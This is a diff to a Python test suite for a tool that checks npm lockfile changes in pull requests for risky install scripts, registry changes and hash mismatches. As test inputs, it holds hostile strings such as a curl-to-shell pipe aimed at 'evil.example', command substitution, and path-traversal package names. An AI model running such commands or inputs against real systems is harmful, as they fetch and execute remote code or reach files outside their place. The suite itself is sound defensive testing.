@@ -6,8 +6,10 @@ registry the base lists. No test reaches the internet: each package is an archiv
 server on 127.0.0.1.
 """
 import ast
+import base64
 import copy
 import gzip
+import hashlib
 import http.server
 import importlib.util
 import io
@@ -158,6 +160,10 @@ class Case(unittest.TestCase):
             raise answer
         return answer if isinstance(answer, bytes) else published(answer)
 
+    @staticmethod
+    def matches(_data, _integrity):
+        """Stands in for check_integrity, since the hashes in these lockfiles are made up."""
+
     def write_side(self, side, files, scan):
         folder = self.dir / side
         folder.mkdir()
@@ -176,7 +182,7 @@ class Case(unittest.TestCase):
         self.write_side("base", base, osv_base)
         self.write_side("head", head, osv_head)
         out, summary = self.dir / "report.json", self.dir / "summary.md"
-        with mock.patch.object(diff, "download", self.serve):
+        with mock.patch.object(diff, "download", self.serve), mock.patch.object(diff, "check_integrity", self.matches):
             code = diff.run(str(self.dir / "base"), str(self.dir / "head"), str(self.dir / "osv-base.json"),
                             str(self.dir / "osv-head.json"), str(out), str(summary), npmrc_name=NPMRC_STAND_IN)
         self.assertEqual(code, 0)
@@ -198,7 +204,7 @@ class Case(unittest.TestCase):
 
     def main(self):
         """The command line in this process, so its downloads can be stood in for."""
-        with mock.patch.object(diff, "download", self.serve):
+        with mock.patch.object(diff, "download", self.serve), mock.patch.object(diff, "check_integrity", self.matches):
             self.assertEqual(diff.main(self.arguments()), 0)
         return self.written()
 
@@ -711,7 +717,7 @@ class HidingAChange(Case):
             findings = diff.Findings()
             diff.compare_links({"packages": base, "lock_status": "ok"},
                                {"packages": dict(base, **more), "lock_status": "ok"}, findings)
-            self.assertEqual([item["detail"] for item, _t, _v in findings.items], [detail])
+            self.assertEqual([item["detail"] for item, *_rest in findings.items], [detail])
 
     def test_the_same_request_again_isnt_new_when_a_version_moves(self):
         def side(version, asker):
@@ -784,7 +790,7 @@ class HidingAChange(Case):
                 findings, head = diff.Findings(), {"node_modules/a": {"resolved": "vendor/a", "link": link}}
                 diff.compare_links({"packages": {"node_modules/a": pkg("a", "1.0.0")}, "lock_status": "ok"},
                                    {"packages": head, "lock_status": "ok"}, findings)
-                self.assertEqual([item["detail"] for item, _t, _v in findings.items],
+                self.assertEqual([item["detail"] for item, *_rest in findings.items],
                                  ["was an installed package, and now links to the local folder vendor/a"])
 
     def test_a_retargeted_link(self):
@@ -823,7 +829,7 @@ class HidingAChange(Case):
     def settings_changed(was, now):
         findings = diff.Findings()
         diff.compare_npmrc({"npmrc_status": "ok", "npmrc": was}, {"npmrc_status": "ok", "npmrc": now}, findings)
-        return [item["detail"] for item, _t, _v in findings.ordered()]
+        return [item["detail"] for item, *_rest in findings.ordered()]
 
     def test_a_registry_setting_behind_a_comment_only_python_would_split(self):
         for separator in "\u2028\u2029\x85\x0b\x0c":
@@ -886,7 +892,7 @@ class HidingAChange(Case):
         self.assertIn("a key npm doesn't write, Version", self.of(report, "NPM-SOURCE-UNEXPECTED")[0]["detail"])
         findings = diff.Findings()
         diff.parse_lock({"lockfileVersion": 3, "packages": {}, "Packages": {}}, "x", findings)
-        self.assertEqual([i["detail"] for i, _t, _v in findings.items],
+        self.assertEqual([i["detail"] for i, *_rest in findings.items],
                          ["x has a key spelled Packages, which npm ignores and a scanner may not"])
 
     def test_the_places_npm_looks_when_there_is_no_resolved(self):
@@ -908,7 +914,7 @@ class HidingAChange(Case):
         via, flagged = {"base": diff.Via(trees[0], findings), "head": diff.Via(trees[1], findings)}, {}
         diff.compare_entries(trees[0], trees[1], via, findings)
         diff.compare_sources(trees[0], trees[1], [], via, findings)
-        return [item for item, _t, _v in findings.ordered()]
+        return [item for item, *_rest in findings.ordered()]
 
     def test_a_bundled_flag_the_pull_request_adds_isnt_believed(self):
         report = self.one(PACKAGES["accepts"], {"version": "1.3.8", "inBundle": True})
@@ -1001,7 +1007,7 @@ class HidingAChange(Case):
             findings = diff.Findings()
             tree_ = dict(diff.unread_tree("head"), packages=packages, lock_status="ok", lock_name="x")
             diff.compare_entries(dict(tree_, packages={}), tree_, {"head": diff.Via(tree_, findings)}, findings)
-        self.assertIn("head/x is too large to check that npm wrote every entry", [i["detail"] for i, _t, _v in findings.items])
+        self.assertIn("head/x is too large to check that npm wrote every entry", [i["detail"] for i, *_rest in findings.items])
 
     def test_a_dependency_the_lockfile_has_no_copy_of(self):
         report, _ = self.compare(tree(), tree(dict(DIRECT, evil="^1.0.0")))
@@ -1020,7 +1026,7 @@ class HidingAChange(Case):
         for side in (base, packages):
             trees.append(dict(diff.unread_tree("x"), packages=lockfile(DIRECT, side)["packages"], lock_status="ok"))
         diff.compare_needs(trees[0], trees[1], findings)
-        return [item for item, _t, _v in findings.ordered()]
+        return [item for item, *_rest in findings.ordered()]
 
     def test_a_copy_that_doesnt_fit_what_now_needs_it(self):
         packages = dict(PACKAGES, express=dict(PACKAGES["express"], dependencies={"accepts": "^2.0.0"}))
@@ -1045,7 +1051,7 @@ class HidingAChange(Case):
             changed = dict(packages, **{"": dict(packages[""], **entry)})
             sides = [dict(diff.unread_tree("x"), packages=side, lock_status="ok") for side in (packages, changed)]
             diff.compare_needs(sides[0], sides[1], findings)
-            return [item["detail"] for item, _t, _v in findings.ordered()]
+            return [item["detail"] for item, *_rest in findings.ordered()]
         self.assertEqual(project(dependencies=dict(DIRECT, evil="*"), bundleDependencies=["evil"]),
                          ["* is needed by the project, and the lockfile has no copy of it"])
         self.assertEqual(project(peerDependencies={"express": "^9.0.0"}),
@@ -1126,7 +1132,7 @@ class HidingAChange(Case):
         findings = diff.Findings()
         with mock.patch.object(diff, "STEPS", 1):
             diff.compare_needs(base, head, findings)
-        self.assertEqual([(item["rule"], item["package"]) for item, _t, _v in findings.ordered()],
+        self.assertEqual([(item["rule"], item["package"]) for item, *_rest in findings.ordered()],
                          [("NPM-INPUT-ERROR", "head/x"), ("NPM-LOCK-INCOMPLETE", "first")])
 
     def test_a_copy_moved_out_of_reach(self):
@@ -1226,7 +1232,7 @@ class HidingAChange(Case):
         findings = diff.Findings()
         diff.compare_links(web("1.0.0"), web("9.0.0"), findings)
         diff.compare_links(web("1.0.0"), web("1.0.0"), findings)
-        self.assertEqual([(i["rule"], i["package"], i["detail"]) for i, _t, _v in findings.ordered()], [
+        self.assertEqual([(i["rule"], i["package"], i["detail"]) for i, *_rest in findings.ordered()], [
             ("NPM-LINK", "packages/web", "the lockfile now lists this local folder as 9.0.0, was 1.0.0")])
 
     def test_a_commit_package_json_and_the_lockfile_disagree_on(self):
@@ -1416,8 +1422,8 @@ class InstallScripts(Case):
         return dict(found, via=list(via)) if via else found
 
     @staticmethod
-    def why(version, reason):
-        return ". {} couldn't be read: {}".format(version, reason)
+    def why(versions, reason):
+        return ". {} couldn't be read: {}".format(versions, reason)
 
     def unknown(self, *reasons):
         return self.finding("unknown", "install scripts unknown" + "".join(self.why(*reason) for reason in reasons))
@@ -1502,8 +1508,10 @@ class InstallScripts(Case):
         failed = diff.Unread("its download failed ({})", "URLError")
         said = "its download failed (URLError)"
         for was, now, expected in (({}, failed, [("1.3.9", said)]), (failed, {}, [("1.3.8", said)]),
-                                   (failed, {"install": "x"}, [("1.3.8", said)]),
-                                   (failed, failed, [("1.3.9", said), ("1.3.8", said)])):
+                                   # There's nothing to compare the new version's script with, so it's shown.
+                                   (failed, {"install": "x"}, [("1.3.8", said + ". The install script in 1.3.9 is x")]),
+                                   (failed, failed, [("1.3.9 and 1.3.8", said)]),
+                                   (failed, diff.Unread("other"), [("1.3.9", "other"), ("1.3.8", said)])):
             with self.subTest(was=was, now=now):
                 self.setUp()
                 self.assertEqual(self.bumped(was, now), [self.unknown(*expected)])
@@ -1511,7 +1519,7 @@ class InstallScripts(Case):
     def reason(self, data):
         """Why a published package with these bytes can't be read."""
         with mock.patch.object(diff, "download", lambda _url, _deadline: data):
-            scripts, why = diff.published_scripts("x", time.monotonic() + 60)
+            scripts, why = diff.published_scripts("x", "", time.monotonic() + 60)
         self.assertIsNone(scripts)
         return why[0].format(*why[1:])
 
@@ -1664,16 +1672,16 @@ class InstallScripts(Case):
                            ("long name and target", raw("x", "y" * 200 + "\0", "K") + raw("x", "package/z\0", "L")
                             + raw("package/z", kind="2", link=b"y") + raw(*self.SCRIPTED) + TAR_END)):
             with self.subTest(archive=name):
-                self.assertEqual(diff.install_scripts(gzip.compress(data), time.monotonic() + 60), {"install": "x"})
+                self.assertEqual(diff.install_scripts(gzip.compress(data), time.monotonic() + 60)[0], {"install": "x"})
 
     def test_the_header_git_archive_writes_doesnt_make_a_package_unknown(self):
         commit = tarfile.TarInfo.create_pax_global_header({"comment": "0" * 40})
         data = gzip.compress(commit + tar(("package/package.json", '{"scripts": {"install": "x"}}')))
-        self.assertEqual(diff.install_scripts(data, time.monotonic() + 60), {"install": "x"})
+        self.assertEqual(diff.install_scripts(data, time.monotonic() + 60)[0], {"install": "x"})
 
     def test_a_package_json_deeper_in_the_archive_isnt_the_packages_own(self):
         data = published({"install": "x"}, ("package/lib/package.json", "{}"), ("package/node_modules/y/package.json", "{}"))
-        self.assertEqual(diff.install_scripts(data, time.monotonic() + 60), {"install": "x"})
+        self.assertEqual(diff.install_scripts(data, time.monotonic() + 60)[0], {"install": "x"})
 
     def test_an_archive_that_isnt_one(self):
         whole = published({"install": "x"})
@@ -1693,7 +1701,7 @@ class InstallScripts(Case):
                 self.assertEqual(self.reason(holding(text)), "the scripts in its package.json aren't text")
         # What npm reads all the same: a byte-order mark, and a script this check doesn't look at.
         self.assertEqual(diff.install_scripts(holding('\ufeff{"scripts": {"test": 1, "install": "x"}}'),
-                                              time.monotonic() + 60), {"install": "x"})
+                                              time.monotonic() + 60)[0], {"install": "x"})
 
     def test_each_size_limit(self):
         for limit, said in (("UNPACKED_LIMIT", "it unpacks to more than 0 MB"),
@@ -1705,8 +1713,21 @@ class InstallScripts(Case):
         with mock.patch.object(diff, "SCRIPT_SECONDS", 0):
             found = self.bumped({}, {"install": "x"})
         said = "the 0 seconds this check has for reading packages ran out"
-        self.assertEqual(found, [self.unknown(("1.3.9", said), ("1.3.8", said))])
+        self.assertEqual(found, [self.unknown(("1.3.9 and 1.3.8", said))])
         self.assertEqual(self.requested, [])
+
+    def test_the_packages_share_one_budget(self):
+        now, serve = [0], self.serve
+
+        def slow(url, deadline):
+            now[0] += 50
+            return serve(url, deadline)
+        added = {name: pkg(name, "1.0.0") for name in ("p1", "p2", "p3", "p4")}
+        with mock.patch.object(diff.time, "monotonic", lambda: now[0]), mock.patch.object(self, "serve", slow):
+            report, _ = self.compare(tree(), tree(dict(DIRECT, **{name: "1.0.0" for name in added}),
+                                                  dict(PACKAGES, **added)))
+        self.assertEqual([f["package"] for f in self.of(report, "NPM-INSTALL-SCRIPT")], ["p3", "p4"])
+        self.assertEqual(len(self.requested), 3)
 
     def test_unpacking_counts_against_the_budget(self):
         with self.assertRaises(diff.Unread) as caught:
@@ -1741,7 +1762,7 @@ class InstallScripts(Case):
                 report, _ = self.compare(*sides)
                 found = self.of(report, "NPM-INSTALL-SCRIPT")
                 self.assertEqual([f["status"] for f in found], ["unknown"])
-                self.assertIn(self.why("1.3.9", said), found[0]["detail"])
+                self.assertRegex(found[0]["detail"], r"1\.3\.9( and 1\.3\.8)? couldn't be read: " + re.escape(said))
                 # The version it replaces is on the public registry, so it's read only where the base lists that.
                 self.assertEqual(self.requested, [self.OLD] if base_list == [NPM] else [])
 
@@ -1769,8 +1790,126 @@ class InstallScripts(Case):
         report, summary = self.compare(tree(), tree(dict(DIRECT, **{name: "1.0.0" for name in added}),
                                                     dict(PACKAGES, **added)))
         self.assertEqual([f["status"] for f in self.of(report, "NPM-INSTALL-SCRIPT")], ["new"] + ["unknown"] * 60)
-        self.assertEqual([f.get("status") for f in report["findings"][-60:]], ["unknown"] * 60)
         self.assertIn("`zz`: new `install` script in `1.0.0`: `node x.js`", summary)
+        # They share a line, that says how many there are and why.
+        self.assertIn("1 NPM-INSTALL-SCRIPT, 60 NPM-INSTALL-SCRIPT unknown, 61 NPM-ADDED", summary)
+        self.assertIn("- **NPM-INSTALL-SCRIPT** unknown for 60 packages, each for the same reason: its download failed "
+                      "(`URLError`). They are `p00`, `p01`, `p02`, `p03`, `p04`, and 55 more\n", summary)
+        self.assertLess(summary.index("unknown for 60"), summary.index("NPM-ADDED** `p00`"))
+        self.assertIn("- and {} more in the JSON report.".format(61 - 48), summary)
+
+    def test_a_project_that_lists_no_registry_is_told_so_once_and_last(self):
+        added = {"p{:03d}".format(i): pkg("p{:03d}".format(i), "1.0.0") for i in range(40)}
+        sides = [tree(), tree(dict(DIRECT, **{name: "1.0.0" for name in added}), dict(PACKAGES, **added))]
+        for side in sides:
+            del side[diff.CONFIG]
+        report, summary = self.compare(*sides)
+        self.assertEqual(self.requested, [])
+        self.assertEqual([f.get("status") for f in report["findings"][-40:]], ["unknown"] * 40)
+        self.assertEqual(summary.count("List it there if you approve it"), 1)
+        self.assertTrue(summary.splitlines()[-1].startswith("- **NPM-INSTALL-SCRIPT** unknown for 40 packages"), summary)
+
+    def test_an_archive_that_was_refused_comes_before_plain_additions(self):
+        self.served[tgz("zz", "1.0.0")] = published({}, ("package/package.json", "{}"))
+        added = {"a": pkg("a", "1.0.0"), "zz": pkg("zz", "1.0.0")}
+        report, _ = self.compare(tree(), tree(dict(DIRECT, a="1", zz="1"), dict(PACKAGES, **added)))
+        self.assertEqual([(f["rule"], f["package"]) for f in report["findings"]],
+                         [("NPM-INSTALL-SCRIPT", "zz"), ("NPM-ADDED", "a"), ("NPM-ADDED", "zz")])
+
+    def test_a_package_that_can_come_inside_another_is_unknown(self):
+        """npm unpacks it from the other's tarball, whatever URL the lockfile gives it."""
+        said = "install scripts unknown. 1.0.0 couldn't be read: it can come inside f's own tarball, which this check " \
+               "doesn't look in for it"
+        outside = {"f": pkg("f", "1.0.0"), "b": pkg("b", "1.0.0")}
+        for key in ("bundleDependencies", "bundledDependencies"):
+            inside = {"f": dict(pkg("f", "1.1.0", {"b": "1.0.0"}), **{key: ["b"]}),
+                      "f/node_modules/b": dict(pkg("b", "1.0.0"), inBundle=True),
+                      "f/node_modules/b/node_modules/c": pkg("c", "1.0.0")}
+            with self.subTest(key=key):
+                self.setUp()
+                # The base already has this version of b, from the registry. That one isn't this one.
+                report, _ = self.compare(tree({"f": "1", "b": "1"}, outside),
+                                         tree({"f": "1", "b": "1"}, dict(inside, b=outside["b"])))
+                self.assertEqual([(f["package"], f["detail"]) for f in self.of(report, "NPM-INSTALL-SCRIPT")],
+                                 [("b", said), ("c", said)])
+                self.assertEqual(sorted(self.requested), [tgz("f", "1.0.0"), tgz("f", "1.1.0")])
+        # What a workspace bundles is for when it's published. npm installs its needs from the registry.
+        packages = {"a": pkg("a", "1.0.0")}
+        base, head = tree({"a": "1"}, packages), tree({"a": "1"}, packages)
+        head["package-lock.json"]["packages"].update({
+            "w": {"version": "1.0.0", "bundleDependencies": ["b"]}, "w/node_modules/b": pkg("b", "1.0.0")})
+        self.setUp()
+        self.compare(base, head)
+        self.assertEqual(self.requested, [tgz("b", "1.0.0")])
+
+    def test_packages_inside_an_archive_are_unknown_and_its_own_scripts_still_compared(self):
+        for name in ("package/node_modules/c/package.json", "package/npm-shrinkwrap.json", "package/package-lock.json",
+                     "package/Node_Modules/c/x", "package/lib/../node_modules/c/x", "package/NODE_M~1/c/x"):
+            with self.subTest(name=name):
+                self.setUp()
+                self.assertEqual(self.bumped({}, published({"install": "x"}, (name, "{}"))), [
+                    self.finding("new", "new install script in 1.3.9, which 1.3.8 didn't have: x", "install", None, "x"),
+                    self.finding("unknown", "install scripts unknown for what's inside 1.3.9: it carries packages of its "
+                                 "own, or a lockfile that lists some, and this check doesn't read those")])
+        for name in ("package/lib/node_modules/c/package.json", "package/lib/package-lock.json", "package/node_modules.js"):
+            with self.subTest(name=name):
+                self.setUp()
+                self.assertEqual(self.bumped({}, published({}, (name, "{}"))), [])
+
+    def test_one_version_from_two_registries_is_read_from_both(self):
+        listed = {diff.CONFIG: {"registry_mirrors": [NPM, ELSEWHERE]}}
+        there = pkg("f", "1.0.0", registry=ELSEWHERE)
+        self.served[there["resolved"]] = {"install": "x"}
+        packages = {"f": pkg("f", "1.0.0"), "a": pkg("a", "1.0.0"), "a/node_modules/f": there}
+        report, _ = self.compare(tree({"a": "1"}, {"a": packages["a"]}, **listed),
+                                 tree({"a": "1", "f": "1"}, packages, **listed))
+        self.assertEqual(sorted(self.requested), sorted([tgz("f", "1.0.0"), there["resolved"]]))
+        self.assertEqual([f["status"] for f in self.of(report, "NPM-INSTALL-SCRIPT")], ["new"])
+
+    def test_the_same_thing_is_said_once(self):
+        # Three replaced versions with one script between them, and one with none.
+        served = {"v1_0_0": "old", "v1_1_0": "old", "v2_0_0": "new"}
+        nested = "a/node_modules/f"
+        self.assertEqual(self.statuses({"f": "1.0.0", nested: "1.1.0"}, {"a/node_modules/b/node_modules/f": "2.0.0"},
+                                       **served), [("changed", "old", "new")])
+        self.assertIn("from 1.0.0, 1.1.0 to 2.0.0", json.dumps(self.written()[0]))
+
+    def test_a_script_shown_under_many_names_cant_fill_memory(self):
+        self.served[tgz("evil", "1.0.0")] = {"install": "x" * 1000}
+        names = ["n{:02d}".format(i) for i in range(20)]
+        added = {name: dict(pkg("evil", "1.0.0"), name="evil") for name in names}
+        with mock.patch.object(diff, "SHOWN_LIMIT", 5000):
+            report, _ = self.compare(tree(), tree(dict(DIRECT, **{name: "npm:evil@1.0.0" for name in names}),
+                                                  dict(PACKAGES, **added)))
+        found = self.of(report, "NPM-INSTALL-SCRIPT")
+        self.assertEqual([f["status"] for f in found], ["new"] * 5 + ["unknown"] * 15)
+        self.assertIn("evil 1.0.0 couldn't be read: the scripts this report shows would come to over", found[-1]["detail"])
+        with mock.patch.object(diff, "SCRIPT_LIMIT", 999):
+            self.assertEqual(self.reason(published({"install": "x" * 1000})), "one of its install scripts is over 0 KB")
+
+    def test_the_bytes_have_to_be_the_ones_the_lockfile_hashes(self):
+        def listed(kind, data):
+            return kind + "-" + base64.b64encode(hashlib.new(kind, data).digest()).decode("ascii")
+        data, other, said = b"these", b"others", "what the registry sent doesn't match the lockfile's hash"
+        for integrity in ("", listed("sha1", data), listed("sha512", data) + "?x", listed("sha512", other) + " " +
+                          listed("sha512", data), listed("sha1", other) + " " + listed("sha512", data)):
+            with self.subTest(integrity=integrity):
+                diff.check_integrity(data, integrity)
+        for integrity, why in ((listed("sha512", other), said), (listed("sha1", data) + " " + listed("sha512", other), said),
+                               ("sha512-", said), ("md5-x", "the lockfile's hash for it is of a kind this check doesn't know")):
+            with self.subTest(integrity=integrity), self.assertRaises(diff.Unread) as caught:
+                diff.check_integrity(data, integrity)
+            self.assertEqual(caught.exception.args[0], why)
+        with mock.patch.object(diff, "download", lambda _url, _deadline: published({})):
+            self.assertEqual(diff.published_scripts("x", listed("sha512", other), time.monotonic() + 60), (None, (said,)))
+            self.assertEqual(diff.published_scripts("x", listed("sha512", published({})), time.monotonic() + 60)[1], None)
+
+    def test_a_name_or_a_version_that_leads_elsewhere_on_the_registry_isnt_asked_for(self):
+        for real, version in (("x%2f..%2f..%2fother/evil", "1.0.0"), ("evil", "1.0.0%2f..%2f..%2fx")):
+            with self.subTest(real=real, version=version):
+                self.setUp()
+                self.compare(tree(), tree(dict(DIRECT, x="1"), dict(PACKAGES, x=dict(pkg(real, version), name=real))))
+                self.assertEqual(self.requested, [])
 
     def test_an_archive_that_names_files_outside_its_folder_writes_nothing(self):
         self.served[self.NEW] = published({"install": "touch x"}, ("../escaped.txt", "y"), ("package/../../up.txt", "y"))
@@ -1795,8 +1934,32 @@ class InstallScripts(Case):
         was, now = ("curl https://" + ":".join(["someone", word]) + "@x.example/y" for word in ("other", part))
         found = self.bumped({"install": was}, {"install": now})
         self.assertEqual([(f["status"], f["before"], f["after"]) for f in found],
-                         [("changed", "curl https://x.example/y", "curl https://x.example/y")])
+                         [("changed", "curl https://[login hidden]@x.example/y", "curl https://[login hidden]@x.example/y")])
+        self.assertIn("They differ only in a login or a value that isn't shown", found[0]["detail"])
         self.assertNotIn(part, self.written()[1] + json.dumps(found))
+
+    def test_nothing_a_shell_would_run_is_hidden(self):
+        for text in ("curl https://evil.example|sh;echo${IFS}a@b.example", "node a.js&&X=1;curl${IFS}evil.example|sh",
+                     "curl https://a.example/$(evil)@b.example", "curl https://a.example`evil`@b.example",
+                     "curl https://evil.example&evil@b.example", "curl https://a.example/?x=$(evil)",
+                     "curl https://a.example/?x=`evil`", "someone:pw@x", "sh -c 'a?b=c'"):
+            with self.subTest(text=text):
+                self.assertEqual(diff.redact_script(text), text)
+        for text, shown in (("curl https://a.example/x?t=1&u=2#y", "curl https://a.example/x?t=[value hidden]&u=[value hidden]#y"),
+                            ("npm i git+ssh://me:pw@h.example/r;node x", "npm i git+ssh://[login hidden]@h.example/r;node x")):
+            with self.subTest(text=text):
+                self.assertEqual(diff.redact_script(text), shown)
+
+    def test_a_long_script_is_searched_for_logins_in_little_time(self):
+        for text in ("a" * 65536, "a://" * 16384, "a://a?" * 10922, "a://" + "?&" * 32766, "a+" * 32768):
+            start = time.monotonic()
+            diff.redact_script(text)
+            self.assertLess(time.monotonic() - start, 5)
+
+    def test_two_long_scripts_that_look_alike_in_the_summary(self):
+        found = self.bumped({"install": "x" * 300 + "a"}, {"install": "x" * 300 + "b"})
+        self.assertIn(". They differ from character 301 on, so read both in the JSON report", found[0]["detail"])
+        self.assertIn("They differ from character `301` on", self.written()[1])
 
 
 class Registry(http.server.BaseHTTPRequestHandler):
@@ -1832,6 +1995,15 @@ class Registry(http.server.BaseHTTPRequestHandler):
 
     def silent(self):
         self.server.done.wait(5)
+
+    def trickle(self):
+        self.wfile.write(b"HTTP/1.1 200 OK\r\nX: ")
+        while not self.server.done.wait(0.05):
+            try:
+                self.wfile.write(b"x")
+                self.wfile.flush()
+            except OSError:
+                return
 
     def huge(self):
         self.answer(200, Content_Length=str(10 ** 12))
@@ -1896,6 +2068,12 @@ class Download(unittest.TestCase):
         self.assertIn("ran out", self.refused("whole", seconds=0))
         with mock.patch.object(diff.urllib.request, "build_opener", side_effect=ConnectionResetError):
             self.assertEqual(self.refused("whole"), "its download failed (ConnectionResetError)")
+
+    def test_a_registry_that_trickles_is_given_up_on_at_the_deadline(self):
+        self.addCleanup(self.server.done.set)
+        start = time.monotonic()
+        self.assertIn("ran out", self.refused("trickle", seconds=0.5))
+        self.assertLess(time.monotonic() - start, 5)
 
     def test_a_registry_that_never_answers_is_given_up_on(self):
         self.addCleanup(self.server.done.set)
